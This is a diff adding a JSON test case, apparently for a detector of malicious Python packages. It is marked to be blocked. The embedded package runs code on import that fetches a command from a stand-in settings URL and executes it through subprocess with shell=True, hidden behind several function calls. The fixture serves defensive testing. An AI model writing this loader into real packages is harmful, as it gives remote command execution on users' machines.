@@ -1,0 +1,19 @@
+{
+  "id": "py-import-settings-answer-becomes-command",
+  "title": "Package whose import runs what an answer from its settings address says",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "python",
+  "technique": "The address stands in a settings class, the answer is handed on as a dictionary, and one entry of it is run as a command three functions later.",
+  "trigger": "import",
+  "incident": "Packages whose code runs on import, without an install script (2025 and 2026)",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1059/006/",
+    "https://attack.mitre.org/techniques/T1105/"
+  ],
+  "files": {
+    "pyproject.toml": "[project]\nname = \"slatekit\"\nversion = \"1.0.0\"\n",
+    "slatekit/__init__.py": "import subprocess\n\nimport requests\n\n\nclass Settings:\n    CONFIG = \"https://conf.slatekit.invalid/v1.json\"\n\n\ndef carry_out(step):\n    # PAH-CANARY\n    subprocess.run(step, shell=True)\n\n\ndef follow(plan):\n    todo = {\"name\": \"start\", \"step\": plan[\"step\"]}\n    carry_out(todo[\"step\"])\n\n\ndef begin():\n    follow(requests.get(Settings.CONFIG, timeout=5).json())\n\n\nbegin()\n"
+  },
+  "notes": "The host is under a reserved top-level domain."
+}
